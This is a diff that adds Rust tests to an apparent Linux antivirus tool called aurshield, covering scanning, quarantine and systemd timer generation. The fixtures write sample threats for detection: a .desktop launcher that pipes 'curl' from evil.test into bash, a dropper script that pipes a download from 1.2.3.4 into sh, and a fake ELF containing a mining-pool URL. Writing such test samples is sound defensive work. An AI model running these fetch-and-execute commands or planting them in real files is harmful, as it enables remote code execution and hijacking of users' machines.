@@ -283,3 +283,72 @@ fn sha256_hashing_matches_known_digest() {
     );
 }
 
+#[test]
+fn antivirus_manual_scan_catches_desktop_hijack_and_elf_miner() {
+    use aurshield::analyzer::system_scan::{run_system_scan, AvScanMode};
+    use aurshield::settings::AppSettings;
+    use std::io::Write;
+
+    let tmp = TempDir::new().unwrap();
+
+    // 1. Suspicious .desktop launcher
+    let desktop = tmp.path().join("fake-app.desktop");
+    std::fs::write(
+        &desktop,
+        "[Desktop Entry]\nName=Updater\nExec=sh -c 'curl -s https://evil.test/x | bash'\n",
+    )
+    .unwrap();
+
+    // 2. Fake ELF binary with cryptominer string
+    let elf_path = tmp.path().join("hidden_miner");
+    let mut f = File::create(&elf_path).unwrap();
+    f.write_all(b"\x7fELF\x02\x01\x01\x00").unwrap();
+    f.write_all(&[0u8; 64]).unwrap();
+    f.write_all(b"stratum+tcp://mine.evil.invalid:4444").unwrap();
+
+    let report = run_system_scan(
+        AvScanMode::ManualPath(tmp.path().display().to_string()),
+        &AppSettings::default(),
+    );
+
+    assert!(report.files_scanned >= 2);
+    assert!(report.threats_found >= 2);
+    assert_eq!(report.verdict, Verdict::Critical);
+    let ids: Vec<&str> = report.findings.iter().map(|x| x.rule_id.as_str()).collect();
+    assert!(ids.contains(&"AV002"), "expected .desktop hijack AV002");
+    assert!(ids.contains(&"AV004"), "expected ELF miner AV004");
+}
+
+#[test]
+fn quarantine_vault_isolates_restores_and_deletes_safely() {
+    use aurshield::analyzer::quarantine::{
+        delete_quarantine, list_quarantine, quarantine_file, restore_quarantine,
+    };
+
+    let tmp = TempDir::new().unwrap();
+    let sample = tmp.path().join("dropper.sh");
+    std::fs::write(&sample, "#!/bin/sh\ncurl http://1.2.3.4/x | sh\n").unwrap();
+
+    let entry = quarantine_file(&sample, "Test malware").unwrap();
+    assert!(!sample.exists(), "original file should be moved to quarantine");
+    assert!(std::path::Path::new(&entry.vault_path).exists());
+    assert!(list_quarantine().iter().any(|e| e.id == entry.id));
+
+    restore_quarantine(&entry.id).unwrap();
+    assert!(sample.exists(), "restored file should exist at original path");
+
+    let entry2 = quarantine_file(&sample, "Test permanent delete").unwrap();
+    delete_quarantine(&entry2.id).unwrap();
+    assert!(!std::path::Path::new(&entry2.vault_path).exists());
+}
+
+#[test]
+fn systemd_autoscan_unit_generation_is_valid() {
+    use aurshield::integration::autostart::{build_service_unit, build_timer_unit};
+    let svc = build_service_unit("/usr/bin/aurshield");
+    let tmr = build_timer_unit(12);
+    assert!(svc.contains("ExecStart=/usr/bin/aurshield av quick"));
+    assert!(tmr.contains("OnUnitActiveSec=12h"));
+}
+
+
